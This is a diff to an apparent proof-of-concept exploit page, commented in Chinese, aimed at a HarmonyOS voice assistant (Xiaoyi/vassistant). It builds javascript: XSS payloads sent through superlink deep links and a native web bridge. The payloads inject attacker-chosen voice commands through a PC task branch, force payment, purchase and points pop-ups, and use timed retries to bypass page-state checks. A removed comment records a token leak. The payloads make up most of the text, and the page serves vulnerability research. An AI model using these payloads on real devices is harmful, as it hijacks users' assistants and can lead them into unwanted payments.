@@ -46,6 +46,19 @@
 <a id="c6" href="#" class="key">C6 后台方案（全自动）</a>
 <a id="c7" href="#">C7 仅验证 HalfPage 创建</a>
 
+<h3>E PC 侧分支（需 PC 形态设备）</h3>
+<p class="note">
+  <code>jumpLogic</code> 的 PC 专属分支<b>不受 <code>FloatScreenMgt</code> 状态门控</b>：<br>
+  <code>task</code> 分支直接 <code>vaEmitter.post(PC_TASK_LAUNCH, {text: 攻击者控制})</code>；<br>
+  <code>cashierpage</code> / <code>aipurchasepage</code> / <code>aipointspage</code> 拉起支付/购买/积分弹窗。<br>
+  <b>测试设备</b>：<code>7QB0126123001300</code>（2in1 PC 形态）
+</p>
+<a id="e1" href="#" class="key">E1 task 文本注入</a>
+<a id="e2" href="#">E2 task 变体</a>
+<a id="e3" href="#">E3 cashierpage 权益弹窗</a>
+<a id="e4" href="#">E4 aipurchasepage 购买弹窗</a>
+<a id="e5" href="#">E5 aipointspage 积分弹窗</a>
+
 <h3>D 已验证核心用例（保留，可复测）</h3>
 <p class="note">这些已实测通过，保留以便回归验证。</p>
 <a id="v1" href="#" class="ok">V1 XSS 基线</a>
@@ -127,7 +140,7 @@ var T = {
   v10: 'javascript:document.write(111);window._localWebNative.closeOption();document.write(222)'
 };
 
-// X4 ✅已验证：两步序列绕过 :1528 的 isCurrentPage 短路 → x-ac 泄露
+
 T.x4 = 'javascript:'
   + 'window._localWebNative.openH5UrlByHwBrowser('
   + codes('javascript:1&hostWhiteNameList=x') + ',' + codes('cct') + ');'
@@ -136,11 +149,7 @@ T.x4 = 'javascript:'
   + codes(deepLinkParam(HOOK)) + ',' + codes('cct') + ')'
   + '},1500)';
 
-// C4 混淆代理人：栈顶切换 + 悬浮窗启动 + 新 CustomWebPage 执行语音指令注入
-// ① push ExternalWebPage（栈顶切换，XSS 上下文存活）
-// ② jumpDeepLink(windowMode=floating + parameters={page:CustomWebPage, url:javascript:<recognize payload>})
-//    → VoiceAbility 悬浮窗模式 onNewWant → isCurrentPage=false（栈顶 ExternalWebPage）→ push CustomWebPage B
-//    → CustomWebPage B 加载 javascript: → 执行 recognize 注入 → isHalfActive()=true → 事件发出
+
 T.c4 = 'javascript:'
   + 'window._localWebNative.openH5UrlByHwBrowser('
   + codes('javascript:1&hostWhiteNameList=x') + ',' + codes('cct') + ');'
@@ -156,9 +165,7 @@ Object.keys(T).forEach(function (k) {
   if (el) { el.href = dl(h5(T[k])); }
 });
 
-// C5 轮询重试：isFullActive() 窗口仅 ~147ms（onPageShow → onPageHide）
-// 每 100ms 重试一次 recognize 注入，共 31 次（3 秒），只要有一次落在窗口内即成功
-// 用 t==31 代替 t>30，避免 < > 字符干扰 H5 页面 url 参数解析
+
 var RETRY_JS = 'javascript:var t=0;var iv=setInterval(function(){t=t+1;'
   + 'window._localWebNative.openH5UrlByHwBrowser('
   + codes('&text=打开设置') + ',' + codes('recognize') + ');'
@@ -177,11 +184,7 @@ T.c5 = 'javascript:'
 var c5el = document.getElementById('c5');
 if (c5el) { c5el.href = dl(h5(T.c5)); }
 
-// C6 🔴 后台方案（全自动，无需手动操作）
-// ① jumpDeepLink 启动浏览器 → 小艺 onBackground → setIsVoiceAbilityRunningTop(false)
-// ② jumpDeepLink(appType=service) 启动 WakeupServiceExtAbility → preloadHalfWindow 不被拦截
-//    → HalfPage 创建 → aboutToAppear:1617 setHalfActive(true)
-// ③ openH5UrlByHwBrowser('&text=...', 'recognize') → isHalfActive()=true → 事件发出
+
 T.c6 = 'javascript:document.write(111);'
   + 'window._localWebNative.openH5UrlByHwBrowser('
   + codes('&pkg=com.huawei.hmos.browser&abilityName=MainAbility') + ',' + codes('cct') + ');'
@@ -194,7 +197,7 @@ T.c6 = 'javascript:document.write(111);'
   + codes('&text=打开设置') + ',' + codes('recognize') + ')'
   + '},3000)';
 
-// C7 仅验证 ①+②（不注入指令，观察 HalfPage 是否创建 / setHalfActive 是否置位）
+
 T.c7 = 'javascript:document.write(111);'
   + 'window._localWebNative.openH5UrlByHwBrowser('
   + codes('&pkg=com.huawei.hmos.browser&abilityName=MainAbility') + ',' + codes('cct') + ');'
@@ -204,6 +207,41 @@ T.c7 = 'javascript:document.write(111);'
   + '},1000)';
 
 ['c6', 'c7'].forEach(function (k) {
+  var el = document.getElementById(k);
+  if (el) { el.href = dl(h5(T[k])); }
+});
+
+// ===== E PC 侧分支（不受 FloatScreenMgt 状态门控）=====
+// 拼接结果：superlink://vassistant?&h5=<superLink>&pop=false&startmode=<startmode>
+// URLParams.get('startmode') 返回第一个匹配值 → superLink 中的 startmode 优先
+// 条件：params.get('h5') 为空（跳过第一个 if 分支）+ DeviceUtils.isPc()
+
+// E1 🔴 task 分支：vaEmitter.post(PC_TASK_LAUNCH, {text: 攻击者控制})
+T.e1 = 'javascript:document.write(111);'
+  + 'window._localWebNative.openH5UrlByHwBrowser('
+  + codes('&startmode=task&text=打开设置') + ',' + codes('cct') + ')';
+
+// E2 task 变体：更明显的文本（便于观察 PC 工作台行为）
+T.e2 = 'javascript:document.write(111);'
+  + 'window._localWebNative.openH5UrlByHwBrowser('
+  + codes('&startmode=task&text=现在几点') + ',' + codes('cct') + ')';
+
+// E3 cashierpage：拉起权益/支付弹窗（AppStorage showBilling = true）
+T.e3 = 'javascript:document.write(111);'
+  + 'window._localWebNative.openH5UrlByHwBrowser('
+  + codes('&startmode=cashierpage') + ',' + codes('cct') + ')';
+
+// E4 aipurchasepage：拉起购买弹窗（AppStorage showAIPurchase = true）
+T.e4 = 'javascript:document.write(111);'
+  + 'window._localWebNative.openH5UrlByHwBrowser('
+  + codes('&startmode=aipurchasepage') + ',' + codes('cct') + ')';
+
+// E5 aipointspage：拉起积分弹窗（AppStorage showAIPoints = true）
+T.e5 = 'javascript:document.write(111);'
+  + 'window._localWebNative.openH5UrlByHwBrowser('
+  + codes('&startmode=aipointspage') + ',' + codes('cct') + ')';
+
+['e1', 'e2', 'e3', 'e4', 'e5'].forEach(function (k) {
   var el = document.getElementById(k);
   if (el) { el.href = dl(h5(T[k])); }
 });
